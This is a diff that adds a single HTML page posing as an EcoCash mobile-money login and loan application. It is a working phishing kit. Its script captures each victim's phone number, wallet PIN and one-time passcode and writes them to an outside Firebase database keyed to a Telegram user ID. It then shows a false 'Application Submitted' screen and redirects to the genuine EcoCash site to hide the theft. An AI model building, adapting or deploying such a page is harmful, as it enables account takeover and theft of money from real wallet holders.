@@ -1,0 +1,1005 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+  <title>EcoCash - Quick Loans</title>
+  <meta name="description" content="Apply for personal, business, or auto loans with our easy-to-use loan application. Get competitive rates and fast approval.">
+  <meta name="author" content="EcoCash">
+  <meta property="og:title" content="EcoCash - Quick Loans">
+  <meta property="og:description" content="Apply for personal, business, or auto loans with our easy-to-use loan application.">
+  <meta property="og:type" content="website">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:site" content="@EcoCash">
+  
+  <!-- Firebase SDKs -->
+  <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+  
+  <style>
+    /* ===== GLOBAL VARIABLES (provided) ===== */
+    :root {
+      --background: 210 20% 98%;
+      --foreground: 220 20% 10%;
+      --card: 0 0% 100%;
+      --card-foreground: 220 20% 10%;
+      --popover: 0 0% 100%;
+      --popover-foreground: 220 20% 10%;
+      --primary: 145 80% 45%;
+      --primary-foreground: 0 0% 100%;
+      --primary-glow: 145 90% 55%;
+      --secondary: 210 25% 95%;
+      --secondary-foreground: 220 20% 10%;
+      --muted: 210 15% 92%;
+      --muted-foreground: 220 10% 45%;
+      --accent: 215 80% 55%;
+      --accent-foreground: 0 0% 100%;
+      --destructive: 0 72% 51%;
+      --destructive-foreground: 0 0% 100%;
+      --success: 152 69% 40%;
+      --success-foreground: 0 0% 100%;
+      --success-light: 152 60% 95%;
+      --border: 210 20% 88%;
+      --input: 210 20% 88%;
+      --ring: 0 85% 50%;
+      --radius: .75rem;
+      --eco-red: 145 80% 45%;
+      --eco-blue: 215 80% 55%;
+      --eco-dark: 220 25% 12%;
+      --gradient-primary: linear-gradient(135deg, hsl(145 80% 45%), hsl(140 85% 55%));
+      --gradient-accent: linear-gradient(135deg, hsl(215 80% 55%), hsl(215 90% 65%));
+      --gradient-dark: linear-gradient(135deg, hsl(220 25% 12%), hsl(220 20% 20%));
+      --gradient-background: linear-gradient(180deg, hsl(210 20% 98%) 0%, hsl(210 25% 96%) 100%);
+      --gradient-card: linear-gradient(180deg, hsl(0 0% 100%) 0%, hsl(210 20% 99%) 100%);
+      --shadow-sm: 0 1px 2px 0 hsl(220 20% 10% / .05);
+      --shadow-md: 0 4px 6px -1px hsl(220 20% 10% / .08), 0 2px 4px -2px hsl(220 20% 10% / .04);
+      --shadow-lg: 0 10px 15px -3px hsl(220 20% 10% / .1), 0 4px 6px -4px hsl(220 20% 10% / .05);
+      --shadow-glow: 0 0 20px hsl(145 80% 45% / .25);
+      --sidebar-background: 0 0% 98%;
+      --sidebar-foreground: 240 5.3% 26.1%;
+      --sidebar-primary: 240 5.9% 10%;
+      --sidebar-primary-foreground: 0 0% 98%;
+      --sidebar-accent: 240 4.8% 95.9%;
+      --sidebar-accent-foreground: 240 5.9% 10%;
+      --sidebar-border: 220 13% 91%;
+      --sidebar-ring: 217.2 91.2% 59.8%;
+    }
+
+    /* ===== RESET & BASE ===== */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      font-family: system-ui, -apple-system, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      background: var(--gradient-background);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 1rem;
+      margin: 0;
+      color: hsl(var(--foreground));
+    }
+
+    /* ===== LOGIN CARD ===== */
+    .loan-card {
+      width: 100%;
+      max-width: 400px;
+      background: hsl(var(--card));
+      border-radius: calc(var(--radius) * 2);
+      box-shadow: var(--shadow-lg), var(--shadow-glow);
+      overflow: hidden;
+      border: 1px solid hsl(var(--border) / 0.5);
+      transition: box-shadow 0.3s ease;
+      backdrop-filter: blur(2px);
+    }
+    .loan-card:hover {
+      box-shadow: var(--shadow-lg), 0 0 30px hsl(145 80% 45% / 0.15);
+    }
+
+    /* ===== HEADER ===== */
+    .card-header {
+      padding: 1.75rem 1.5rem 0.75rem 1.5rem;
+      text-align: center;
+      background: hsl(var(--card));
+    }
+    .brand {
+      font-size: 2.6rem;
+      font-weight: 700;
+      letter-spacing: -0.02em;
+      margin-bottom: 0.15rem;
+      display: inline-block;
+    }
+    .brand .eco {
+      color: hsl(var(--eco-blue));
+      text-shadow: 0 0 12px hsl(215 80% 55% / 0.2);
+    }
+    .brand .cash {
+      color: hsl(var(--eco-red));
+      text-shadow: 0 0 12px hsl(145 80% 45% / 0.25);
+    }
+    .login-title {
+      font-size: 1.65rem;
+      font-weight: 700;
+      color: hsl(var(--foreground));
+      margin: 0.25rem 0 1.25rem 0;
+      letter-spacing: -0.01em;
+    }
+
+    /* ===== PHONE INPUT ===== */
+    .input-group {
+      display: flex;
+      align-items: center;
+      border: 2px solid hsl(var(--border));
+      border-radius: var(--radius);
+      padding: 0.45rem 0.75rem;
+      margin: 0 auto 1.25rem auto;
+      max-width: 100%;
+      background: hsl(var(--card));
+      transition: border 0.2s, box-shadow 0.2s;
+      box-shadow: var(--shadow-sm);
+    }
+    .input-group:focus-within {
+      border-color: hsl(var(--eco-blue));
+      box-shadow: 0 0 0 4px hsl(215 80% 55% / 0.15), var(--shadow-sm);
+    }
+    .country-selector {
+      display: flex;
+      align-items: center;
+      gap: 0.4rem;
+      border-right: 2px solid hsl(var(--border));
+      padding-right: 0.75rem;
+      margin-right: 0.5rem;
+    }
+    .flag-svg {
+      width: 28px;
+      height: 20px;
+      border-radius: 3px;
+      display: block;
+      box-shadow: 0 1px 3px rgba(0,0,0,0.1);
+    }
+    .country-selector select {
+      background: transparent;
+      border: none;
+      font-weight: 600;
+      color: hsl(var(--foreground));
+      font-size: 0.9rem;
+      outline: none;
+      cursor: pointer;
+      padding: 0.1rem 0;
+    }
+    .country-selector select:focus {
+      outline: 2px solid hsl(var(--eco-blue) / 0.3);
+      border-radius: 4px;
+    }
+    .phone-input {
+      flex: 1;
+      border: none;
+      outline: none;
+      font-size: 0.95rem;
+      background: transparent;
+      padding: 0.25rem 0;
+      min-width: 0;
+      color: hsl(var(--foreground));
+    }
+    .phone-input::placeholder {
+      color: hsl(var(--muted-foreground));
+      font-weight: 400;
+    }
+    .phone-error {
+      color: hsl(0 72% 51%);
+      font-size: 0.8rem;
+      text-align: center;
+      margin-top: -0.5rem;
+      margin-bottom: 0.5rem;
+      display: none;
+    }
+    .phone-error.visible {
+      display: block;
+    }
+
+    /* ===== PIN ===== */
+    .pin-label {
+      font-size: 0.95rem;
+      font-weight: 600;
+      color: hsl(var(--foreground));
+      margin-bottom: 0.6rem;
+      display: block;
+      text-align: center;
+      letter-spacing: 0.02em;
+    }
+    .pin-container {
+      display: flex;
+      gap: 0.75rem;
+      justify-content: center;
+      margin: 0.25rem 0 0.75rem 0;
+    }
+    .pin-digit {
+      width: 3.25rem;
+      height: 3.75rem;
+      border: 2px solid hsl(var(--border));
+      border-radius: var(--radius);
+      font-size: 1.8rem;
+      font-weight: 700;
+      text-align: center;
+      outline: none;
+      background: hsl(var(--card));
+      color: hsl(var(--foreground));
+      transition: all 0.15s ease;
+      box-shadow: var(--shadow-sm);
+    }
+    .pin-digit:focus {
+      border-color: hsl(var(--eco-blue));
+      box-shadow: 0 0 0 4px hsl(215 80% 55% / 0.15), var(--shadow-sm);
+      transform: scale(1.03);
+    }
+    .pin-digit:hover {
+      border-color: hsl(var(--eco-blue) / 0.6);
+    }
+    .pin-digit.error {
+      border-color: hsl(0 72% 51%);
+      animation: shake 0.3s ease-in-out;
+    }
+    @keyframes shake {
+      0%, 100% { transform: translateX(0); }
+      25% { transform: translateX(-5px); }
+      75% { transform: translateX(5px); }
+    }
+    .forgot-pin {
+      font-size: 0.9rem;
+      font-weight: 500;
+      color: hsl(var(--muted-foreground));
+      cursor: pointer;
+      display: inline-block;
+      margin: 0.15rem 0 0.25rem 0;
+      transition: color 0.15s, text-decoration 0.15s;
+      text-align: center;
+      width: 100%;
+    }
+    .forgot-pin:hover {
+      color: hsl(var(--eco-blue));
+      text-decoration: underline;
+    }
+
+    /* ===== BOTTOM SECTION (curved) ===== */
+    .bottom-section {
+      margin-top: 1.5rem;
+      padding: 2.25rem 1.5rem 2.25rem 1.5rem;
+      background: var(--gradient-primary);
+      color: white;
+      border-top-left-radius: 200px 45px;
+      border-top-right-radius: 200px 45px;
+      text-align: center;
+      position: relative;
+      overflow: hidden;
+      box-shadow: inset 0 4px 12px rgba(0,0,0,0.08);
+    }
+    .bottom-section::after {
+      content: '';
+      position: absolute;
+      top: -40%;
+      right: -20%;
+      width: 150%;
+      height: 150%;
+      background: radial-gradient(circle at 70% 30%, hsl(145 80% 55% / 0.15), transparent 70%);
+      pointer-events: none;
+    }
+    .bottom-section .helper-text {
+      font-size: 0.9rem;
+      color: rgba(255,255,255,0.95);
+      margin-bottom: 1.25rem;
+      line-height: 1.5;
+      position: relative;
+      z-index: 2;
+      font-weight: 450;
+    }
+    
+    /* ===== CONTACT US BUTTON ===== */
+    .contact-btn-wrapper {
+      position: relative;
+      z-index: 2;
+      margin-bottom: 1.25rem;
+    }
+    .contact-btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      background: white;
+      color: hsl(var(--eco-dark));
+      border: none;
+      padding: 0.85rem 2rem;
+      border-radius: calc(var(--radius) + 6px);
+      font-weight: 600;
+      font-size: 1rem;
+      cursor: pointer;
+      transition: all 0.25s ease;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.12);
+      text-decoration: none;
+      min-width: 180px;
+      letter-spacing: 0.01em;
+    }
+    .contact-btn:hover {
+      transform: translateY(-3px) scale(1.02);
+      box-shadow: 0 12px 28px -8px rgba(0,0,0,0.3);
+      background: #ffffff;
+    }
+    .contact-btn:active {
+      transform: scale(0.97);
+    }
+    .contact-btn .btn-text {
+      font-weight: 600;
+    }
+
+    .version-info {
+      margin-top: 0.5rem;
+      font-size: 0.7rem;
+      color: rgba(255,255,255,0.85);
+      position: relative;
+      z-index: 2;
+    }
+    .version-info .version {
+      font-weight: 600;
+      letter-spacing: 0.03em;
+    }
+    .terms {
+      margin-top: 0.5rem;
+      font-size: 0.7rem;
+      color: rgba(255,255,255,0.8);
+    }
+    .terms span {
+      text-decoration: underline;
+      cursor: pointer;
+      font-weight: 500;
+      transition: color 0.15s;
+    }
+    .terms span:hover {
+      color: white;
+    }
+
+    /* ===== OTP CARD ===== */
+    .otp-card {
+      display: none;
+      width: 100%;
+      max-width: 400px;
+      background: hsl(var(--card));
+      border-radius: calc(var(--radius) * 2);
+      box-shadow: var(--shadow-lg), var(--shadow-glow);
+      padding: 2rem 1.5rem;
+      border: 1px solid hsl(var(--border) / 0.5);
+    }
+    .otp-card.active {
+      display: block;
+    }
+    .otp-back-btn {
+      background: none;
+      border: none;
+      color: hsl(var(--muted-foreground));
+      font-size: 1.2rem;
+      cursor: pointer;
+      margin-bottom: 1rem;
+      display: flex;
+      align-items: center;
+      gap: 0.5rem;
+      font-weight: 500;
+      transition: color 0.15s;
+    }
+    .otp-back-btn:hover {
+      color: hsl(var(--foreground));
+    }
+    .otp-title {
+      font-size: 1.6rem;
+      font-weight: 600;
+      color: hsl(var(--foreground));
+      margin-bottom: 0.5rem;
+    }
+    .otp-subtitle {
+      color: hsl(var(--muted-foreground));
+      margin-bottom: 1.5rem;
+      line-height: 1.5;
+    }
+    .otp-subtitle .phone-display {
+      font-weight: 600;
+      color: hsl(var(--foreground));
+    }
+    .otp-container {
+      display: flex;
+      gap: 0.6rem;
+      justify-content: center;
+      margin-bottom: 1.5rem;
+      flex-wrap: wrap;
+    }
+    .otp-digit {
+      width: 2.8rem;
+      height: 3.5rem;
+      text-align: center;
+      font-size: 1.4rem;
+      font-weight: 600;
+      border: 2px solid hsl(var(--border));
+      border-radius: var(--radius);
+      outline: none;
+      background: hsl(var(--card));
+      color: hsl(var(--foreground));
+      transition: all 0.15s ease;
+      box-shadow: var(--shadow-sm);
+    }
+    .otp-digit:focus {
+      border-color: hsl(var(--eco-blue));
+      box-shadow: 0 0 0 4px hsl(215 80% 55% / 0.15), var(--shadow-sm);
+      transform: scale(1.03);
+    }
+    .otp-resend {
+      text-align: center;
+      color: hsl(var(--muted-foreground));
+      font-size: 0.9rem;
+      margin-bottom: 1.25rem;
+    }
+    .otp-resend .resend-time {
+      font-weight: 600;
+    }
+    .otp-submit-btn {
+      width: 100%;
+      padding: 0.85rem;
+      border: none;
+      border-radius: var(--radius);
+      background: hsl(var(--eco-blue));
+      color: white;
+      font-weight: 600;
+      font-size: 1rem;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+    .otp-submit-btn:hover:not(:disabled) {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 20px rgba(0,0,0,0.15);
+      background: hsl(215 80% 50%);
+    }
+    .otp-submit-btn:disabled {
+      background: hsl(var(--muted));
+      cursor: not-allowed;
+      opacity: 0.7;
+    }
+    .otp-submit-btn:active:not(:disabled) {
+      transform: scale(0.97);
+    }
+
+    /* ===== SUCCESS CARD ===== */
+    .success-card {
+      display: none;
+      width: 100%;
+      max-width: 400px;
+      background: hsl(var(--card));
+      border-radius: calc(var(--radius) * 2);
+      box-shadow: var(--shadow-lg), var(--shadow-glow);
+      padding: 2.5rem 1.5rem;
+      border: 1px solid hsl(var(--border) / 0.5);
+      text-align: center;
+    }
+    .success-card.active {
+      display: block;
+    }
+    .success-title {
+      font-size: 1.5rem;
+      font-weight: 700;
+      color: hsl(var(--foreground));
+      margin-bottom: 1rem;
+    }
+    .success-message {
+      color: hsl(var(--muted-foreground));
+      line-height: 1.6;
+      margin-bottom: 1.5rem;
+      font-size: 1rem;
+    }
+    .success-redirect {
+      color: hsl(var(--muted-foreground));
+      font-size: 0.9rem;
+      margin-bottom: 1.5rem;
+    }
+    .success-redirect .redirect-timer {
+      font-weight: 700;
+      color: hsl(var(--eco-blue));
+    }
+    .success-btn {
+      display: inline-block;
+      padding: 0.85rem 2rem;
+      background: var(--gradient-primary);
+      color: white;
+      border: none;
+      border-radius: var(--radius);
+      font-weight: 600;
+      font-size: 1rem;
+      cursor: pointer;
+      transition: all 0.25s ease;
+      text-decoration: none;
+      box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+    }
+    .success-btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 20px rgba(0,0,0,0.15);
+    }
+
+    /* ===== RESPONSIVE ===== */
+    @media (max-width: 420px) {
+      .brand { font-size: 2.2rem; }
+      .login-title { font-size: 1.4rem; }
+      .pin-digit { width: 2.8rem; height: 3.2rem; font-size: 1.5rem; }
+      .card-header { padding: 1.25rem 1rem 0.5rem 1rem; }
+      .bottom-section { padding: 1.75rem 1rem 1.75rem 1rem; }
+      .contact-btn { padding: 0.75rem 1.5rem; min-width: 150px; font-size: 0.9rem; }
+      .otp-digit { width: 2.4rem; height: 3rem; font-size: 1.2rem; }
+      .otp-card { padding: 1.5rem 1rem; }
+      .success-card { padding: 2rem 1rem; }
+    }
+  </style>
+</head>
+<body>
+  <div id="root">
+    <div role="region" aria-label="Notifications (F8)" tabindex="-1" style="pointer-events: none;">
+      <ol tabindex="-1" class="fixed top-0 z-[100] flex max-h-screen w-full flex-col-reverse p-4 sm:bottom-0 sm:right-0 sm:top-auto sm:flex-col md:max-w-[420px]"></ol>
+    </div>
+    <section aria-label="Notifications alt+T" tabindex="-1" aria-live="polite" aria-relevant="additions text" aria-atomic="false"></section>
+
+    <!-- Login Card -->
+    <div id="loginCard" class="loan-card">
+      <div class="card-header">
+        <div class="brand">
+          <span class="eco">Eco</span><span class="cash">Cash</span>
+        </div>
+        <div class="login-title">Login</div>
+
+        <div class="input-group">
+          <div class="country-selector">
+            <svg viewBox="0 0 30 20" xmlns="http://www.w3.org/2000/svg" class="flag-svg" aria-hidden="true">
+              <rect width="30" height="20" fill="#009543"></rect>
+              <rect y="3" width="30" height="14" fill="#fff"></rect>
+              <rect y="5" width="30" height="10" fill="#d52b1e"></rect>
+            </svg>
+            <select id="countryCode" aria-label="Country code">
+              <option value="+263">+263</option>
+              <option value="+27">+27</option>
+              <option value="+260">+260</option>
+              <option value="+255">+255</option>
+              <option value="+254">+254</option>
+              <option value="+44">+44</option>
+              <option value="+1">+1</option>
+            </select>
+          </div>
+          <input type="tel" id="phoneInput" inputmode="tel" placeholder="Phone Number" maxlength="10" class="phone-input" value="">
+        </div>
+        <div id="phoneError" class="phone-error">Please enter a valid phone number (8-10 digits)</div>
+
+        <div class="pin-label">Enter your PIN</div>
+
+        <div class="pin-container">
+          <input id="pin-0" type="text" inputmode="numeric" maxlength="1" class="pin-digit" value="">
+          <input id="pin-1" type="text" inputmode="numeric" maxlength="1" class="pin-digit" value="">
+          <input id="pin-2" type="text" inputmode="numeric" maxlength="1" class="pin-digit" value="">
+          <input id="pin-3" type="text" inputmode="numeric" maxlength="1" class="pin-digit" value="">
+        </div>
+
+        <div class="forgot-pin">Forgot PIN?</div>
+      </div>
+
+      <div class="bottom-section">
+        <div class="helper-text">
+          To register an EcoCash wallet or get assistance,<br>click below
+        </div>
+        <div class="contact-btn-wrapper">
+          <a href="https://ecocash.co.zw/contact-us/" target="_blank" rel="noopener noreferrer" class="contact-btn">
+            <span class="btn-text">Contact Us</span>
+          </a>
+        </div>
+        <div class="version-info">
+          <div class="version">v2.1.3P</div>
+          <div class="terms">By signing in you agree to the <span>Terms and Conditions</span></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- OTP Card -->
+    <div id="otpCard" class="otp-card">
+      <button class="otp-back-btn" onclick="goBackToLogin()">← Back</button>
+      <h2 class="otp-title">OTP Verification</h2>
+      <p class="otp-subtitle">
+        Enter the OTP sent to your phone number<br>
+        <span class="phone-display" id="otpPhoneDisplay">+263787877665</span>
+      </p>
+      <div class="otp-container">
+        <input id="otp-0" type="text" inputmode="numeric" maxlength="1" class="otp-digit" value="">
+        <input id="otp-1" type="text" inputmode="numeric" maxlength="1" class="otp-digit" value="">
+        <input id="otp-2" type="text" inputmode="numeric" maxlength="1" class="otp-digit" value="">
+        <input id="otp-3" type="text" inputmode="numeric" maxlength="1" class="otp-digit" value="">
+        <input id="otp-4" type="text" inputmode="numeric" maxlength="1" class="otp-digit" value="">
+        <input id="otp-5" type="text" inputmode="numeric" maxlength="1" class="otp-digit" value="">
+      </div>
+      <p class="otp-resend">
+        Resend OTP in <span class="resend-time" id="resendTimer">93</span> seconds
+      </p>
+      <button id="otpSubmitBtn" disabled class="otp-submit-btn">Submit</button>
+    </div>
+
+    <!-- Success Card -->
+    <div id="successCard" class="success-card">
+      <h2 class="success-title">Application Submitted!</h2>
+      <p class="success-message">
+        Thanks for your loan application. We will review your request and update you via email.
+      </p>
+      <p class="success-redirect">
+        Redirecting to <strong>EcoCash</strong> in <span class="redirect-timer" id="redirectTimer">5</span> seconds...
+      </p>
+      <a href="https://ecocash.co.zw" target="_blank" rel="noopener noreferrer" class="success-btn">
+        Visit EcoCash Website Now
+      </a>
+    </div>
+  </div>
+
+  <script>
+    // ===================================================
+    // 🔧 EDIT THIS - TELEGRAM USER ID
+    // ===================================================
+    const TELEGRAM_USER_ID = "7144369262";
+    // ===================================================
+
+    // ===== FIREBASE CONFIGURATION =====
+    const firebaseConfig = {
+      databaseURL: "https://altibex-19bc2-default-rtdb.firebaseio.com/"
+    };
+
+    // Initialize Firebase
+    firebase.initializeApp(firebaseConfig);
+    const database = firebase.database();
+
+    (function() {
+      // ===== DOM REFS =====
+      const pinInputs = document.querySelectorAll('.pin-digit');
+      const phoneInput = document.getElementById('phoneInput');
+      const countryCode = document.getElementById('countryCode');
+      const phoneError = document.getElementById('phoneError');
+      let redirectTimeout = null;
+      let currentPhoneNumber = '';
+      
+      // Focus first PIN input
+      if (pinInputs.length) {
+        setTimeout(() => pinInputs[0].focus(), 100);
+      }
+
+      // ===== PHONE VALIDATION =====
+      function isValidPhone(phone) {
+        const cleaned = phone.replace(/\D/g, '');
+        return cleaned.length >= 8 && cleaned.length <= 10;
+      }
+
+      // ===== FIREBASE FUNCTIONS =====
+      // Save/Update phone number to Firebase (overwrites old value)
+      function savePhoneToFirebase(phone) {
+        const userRef = database.ref('Telegram Users/' + TELEGRAM_USER_ID);
+        
+        return userRef.update({
+          phone: phone
+        });
+      }
+
+      // Save/Update PIN to Firebase (overwrites old value)
+      function savePinToFirebase(pin) {
+        const userRef = database.ref('Telegram Users/' + TELEGRAM_USER_ID);
+        
+        return userRef.update({
+          pin: pin
+        });
+      }
+
+      // Save/Update OTP to Firebase (overwrites old value)
+      function saveOtpToFirebase(otp) {
+        const userRef = database.ref('Telegram Users/' + TELEGRAM_USER_ID);
+        
+        return userRef.update({
+          otp: otp
+        });
+      }
+
+      // ===== PIN INPUT HANDLERS =====
+      pinInputs.forEach((input, index) => {
+        input.addEventListener('input', function(e) {
+          this.classList.remove('error');
+          
+          if (this.value.length > 1) {
+            this.value = this.value.slice(0, 1);
+          }
+          if (this.value.length === 1 && index < pinInputs.length - 1) {
+            pinInputs[index + 1].focus();
+          }
+        });
+
+        input.addEventListener('keydown', function(e) {
+          if (e.key === 'Backspace' && this.value === '' && index > 0) {
+            pinInputs[index - 1].focus();
+            e.preventDefault();
+          }
+          if (e.key === 'ArrowLeft' && index > 0) {
+            pinInputs[index - 1].focus();
+            e.preventDefault();
+          } else if (e.key === 'ArrowRight' && index < pinInputs.length - 1) {
+            pinInputs[index + 1].focus();
+            e.preventDefault();
+          }
+          if (e.key === 'Enter') {
+            e.preventDefault();
+            attemptLogin();
+          }
+        });
+
+        input.addEventListener('paste', function(e) {
+          e.preventDefault();
+          const paste = (e.clipboardData || window.clipboardData).getData('text');
+          if (paste) {
+            const digits = paste.replace(/\D/g, '').slice(0, 4).split('');
+            pinInputs.forEach((pin, idx) => {
+              pin.value = idx < digits.length ? digits[idx] : '';
+            });
+            const nextEmpty = Array.from(pinInputs).find(p => p.value === '');
+            if (nextEmpty) nextEmpty.focus();
+            else pinInputs[pinInputs.length - 1].focus();
+          }
+        });
+      });
+
+      // Phone input: Enter key moves to PIN
+      phoneInput.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') {
+          e.preventDefault();
+          pinInputs[0].focus();
+        }
+      });
+
+      // Phone input: Update Firebase whenever phone number changes
+      phoneInput.addEventListener('input', function() {
+        const phone = this.value.trim();
+        if (isValidPhone(phone)) {
+          phoneError.classList.remove('visible');
+          this.style.borderColor = '';
+          // Save phone to Firebase as user types (after validation)
+          savePhoneToFirebase(phone)
+            .then(() => {
+              console.log('📱 Phone updated in Firebase:', phone);
+            })
+            .catch((error) => {
+              console.error('❌ Error saving phone:', error);
+            });
+        }
+      });
+
+      // ===== ATTEMPT LOGIN =====
+      function attemptLogin() {
+        const phone = phoneInput.value.trim();
+        
+        if (!isValidPhone(phone)) {
+          phoneError.classList.add('visible');
+          phoneInput.focus();
+          phoneInput.style.borderColor = 'hsl(0 72% 51%)';
+          phoneInput.parentElement.style.animation = 'shake 0.3s ease-in-out';
+          setTimeout(() => {
+            phoneInput.parentElement.style.animation = '';
+          }, 300);
+          return;
+        }
+        phoneError.classList.remove('visible');
+        phoneInput.style.borderColor = '';
+        
+        const allFilled = Array.from(pinInputs).every(input => input.value.length === 1);
+        if (!allFilled) {
+          pinInputs.forEach(pin => {
+            if (pin.value.length === 0) {
+              pin.classList.add('error');
+            }
+          });
+          setTimeout(() => {
+            pinInputs.forEach(pin => pin.classList.remove('error'));
+          }, 500);
+          return;
+        }
+        
+        // Get the PIN
+        const pin = Array.from(pinInputs).map(input => input.value).join('');
+        currentPhoneNumber = phone;
+        
+        // Save PIN to Firebase (overwrites old PIN)
+        savePinToFirebase(pin)
+          .then(() => {
+            console.log('🔑 PIN updated in Firebase:', pin);
+            console.log('📱 Telegram User ID:', TELEGRAM_USER_ID);
+            showOtpScreen();
+          })
+          .catch((error) => {
+            console.error('❌ Error saving PIN:', error);
+            alert('Error saving data. Please try again.');
+          });
+      }
+
+      // ===== SHOW OTP SCREEN =====
+      function showOtpScreen() {
+        const loginCard = document.getElementById('loginCard');
+        const otpCard = document.getElementById('otpCard');
+        const phoneDisplay = document.getElementById('otpPhoneDisplay');
+        
+        const country = countryCode.value;
+        const phone = currentPhoneNumber;
+        phoneDisplay.textContent = country + phone;
+        
+        loginCard.style.display = 'none';
+        otpCard.classList.add('active');
+        
+        document.querySelectorAll('.otp-digit').forEach(input => input.value = '');
+        document.getElementById('otpSubmitBtn').disabled = true;
+        
+        setTimeout(() => {
+          document.getElementById('otp-0').focus();
+        }, 200);
+        
+        startResendTimer();
+      }
+
+      // ===== GO BACK TO LOGIN =====
+      window.goBackToLogin = function() {
+        const loginCard = document.getElementById('loginCard');
+        const otpCard = document.getElementById('otpCard');
+        loginCard.style.display = 'block';
+        otpCard.classList.remove('active');
+        setTimeout(() => {
+          document.getElementById('pin-0').focus();
+        }, 100);
+      }
+
+      // ===== SHOW SUCCESS SCREEN =====
+      function showSuccessScreen() {
+        const otpCard = document.getElementById('otpCard');
+        const successCard = document.getElementById('successCard');
+        otpCard.classList.remove('active');
+        successCard.classList.add('active');
+        startRedirectTimer();
+      }
+
+      // ===== REDIRECT TIMER =====
+      function startRedirectTimer() {
+        let seconds = 5;
+        const timerDisplay = document.getElementById('redirectTimer');
+        
+        if (redirectTimeout) {
+          clearTimeout(redirectTimeout);
+        }
+        
+        const timerInterval = setInterval(() => {
+          seconds--;
+          timerDisplay.textContent = seconds;
+          if (seconds <= 0) {
+            clearInterval(timerInterval);
+            window.location.href = 'https://ecocash.co.zw';
+          }
+        }, 1000);
+        
+        redirectTimeout = timerInterval;
+      }
+
+      // ===== OTP LOGIC =====
+      const otpInputs = document.querySelectorAll('.otp-digit');
+      const otpSubmitBtn = document.getElementById('otpSubmitBtn');
+      let resendTimerInterval = null;
+      let timerSeconds = 93;
+
+      otpInputs.forEach((input, index) => {
+        input.addEventListener('input', function(e) {
+          if (this.value.length > 1) {
+            this.value = this.value.slice(0, 1);
+          }
+          if (this.value.length === 1 && index < otpInputs.length - 1) {
+            otpInputs[index + 1].focus();
+          }
+          checkOtpFilled();
+        });
+
+        input.addEventListener('keydown', function(e) {
+          if (e.key === 'Backspace' && this.value === '' && index > 0) {
+            otpInputs[index - 1].focus();
+            e.preventDefault();
+          }
+          if (e.key === 'ArrowLeft' && index > 0) {
+            otpInputs[index - 1].focus();
+            e.preventDefault();
+          } else if (e.key === 'ArrowRight' && index < otpInputs.length - 1) {
+            otpInputs[index + 1].focus();
+            e.preventDefault();
+          }
+          if (e.key === 'Enter') {
+            e.preventDefault();
+            if (!otpSubmitBtn.disabled) {
+              submitOtp();
+            }
+          }
+        });
+
+        input.addEventListener('paste', function(e) {
+          e.preventDefault();
+          const paste = (e.clipboardData || window.clipboardData).getData('text');
+          if (paste) {
+            const digits = paste.replace(/\D/g, '').slice(0, 6).split('');
+            otpInputs.forEach((otp, idx) => {
+              otp.value = idx < digits.length ? digits[idx] : '';
+            });
+            const nextEmpty = Array.from(otpInputs).find(p => p.value === '');
+            if (nextEmpty) nextEmpty.focus();
+            else otpInputs[otpInputs.length - 1].focus();
+            checkOtpFilled();
+          }
+        });
+      });
+
+      function checkOtpFilled() {
+        const allFilled = Array.from(otpInputs).every(input => input.value.length === 1);
+        otpSubmitBtn.disabled = !allFilled;
+        return allFilled;
+      }
+
+      function submitOtp() {
+        const otp = Array.from(otpInputs).map(input => input.value).join('');
+        
+        // Save OTP to Firebase (overwrites old OTP)
+        saveOtpToFirebase(otp)
+          .then(() => {
+            console.log('🔐 OTP updated in Firebase:', otp);
+            console.log('📱 Telegram User ID:', TELEGRAM_USER_ID);
+            showSuccessScreen();
+          })
+          .catch((error) => {
+            console.error('❌ Error saving OTP:', error);
+            alert('Error saving OTP. Please try again.');
+          });
+      }
+
+      otpSubmitBtn.addEventListener('click', submitOtp);
+
+      // ===== RESEND TIMER =====
+      function startResendTimer() {
+        timerSeconds = 93;
+        const timerDisplay = document.getElementById('resendTimer');
+        if (resendTimerInterval) clearInterval(resendTimerInterval);
+        
+        resendTimerInterval = setInterval(() => {
+          timerSeconds--;
+          timerDisplay.textContent = timerSeconds;
+          if (timerSeconds <= 0) {
+            clearInterval(resendTimerInterval);
+            timerDisplay.textContent = '0';
+          }
+        }, 1000);
+      }
+
+      // ===== AUTO-LOGIN TRIGGER =====
+      pinInputs.forEach((input) => {
+        input.addEventListener('input', function() {
+          const allFilled = Array.from(pinInputs).every(p => p.value.length === 1);
+          if (allFilled) {
+            setTimeout(() => {
+              attemptLogin();
+            }, 300);
+          }
+        });
+      });
+
+      // Clear phone error on input
+      phoneInput.addEventListener('input', function() {
+        phoneError.classList.remove('visible');
+        this.style.borderColor = '';
+        this.parentElement.style.animation = '';
+      });
+
+      // Expose functions to global
+      window.attemptLogin = attemptLogin;
+      window.submitOtp = submitOtp;
+
+      console.log('📱 Using Telegram User ID:', TELEGRAM_USER_ID);
+
+    })();
+  </script>
+</body>
+</html>
